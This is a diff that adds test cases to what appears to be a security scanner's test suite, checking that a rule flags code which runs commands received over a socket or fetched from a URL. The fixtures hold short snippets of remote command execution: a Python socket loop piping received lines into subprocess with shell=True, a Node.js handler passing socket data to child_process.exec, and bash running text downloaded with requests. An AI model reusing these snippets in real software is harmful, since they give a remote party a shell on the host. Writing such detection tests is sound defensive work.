@@ -257,3 +257,16 @@ def test_a_shell_script_a_program_writes_is_read_like_a_file_of_its_own(line, ex
 def test_a_program_on_the_command_line_of_a_shell_script_is_read_too(script):
     assert found("014", {"a.sh": script}) == ["high"]
     assert found("051", {"a.sh": script.replace("exec(base64.b64decode", "print((base64.b64decode").replace("eval(atob", "alert((atob")}) == []
+
+
+@pytest.mark.parametrize(("files", "expected"), [
+    ('import socket, subprocess\ns = socket.create_connection(A)\nwhile True:\n    line = s.recv(1024).decode()\n    subprocess.run(line, shell=True)\n', ["high"]),
+    ('import socket, subprocess\ns = socket.create_connection(A)\nn = int(s.recv(4))\nsubprocess.run(f"head -c {n} notes.txt", shell=True)\n', []),
+    ({"a.js": "const cp = require('child_process');\nsock.on('data', (line) => { cp.exec(line.toString()); });\n"}, ["high"]),
+    ({"a.js": "const cp = require('child_process');\nsock.on('data', (line) => { console.log(line); cp.exec('ls notes'); });\n"}, []),
+    ('import subprocess\nsubprocess.run(open("/tmp/next.sh").read(), shell=True)\n', ["medium"]),
+    ('import requests, subprocess\nsubprocess.run(["bash", "-c", requests.get(U).text], shell=True)\n', ["high"]),
+    ('import subprocess\nsubprocess.run(["bash", "-c", "ls notes"], shell=True)\n', []),
+])
+def test_a_command_that_the_other_side_of_a_connection_sends_is_high(files, expected):
+    assert found("051", files) == expected
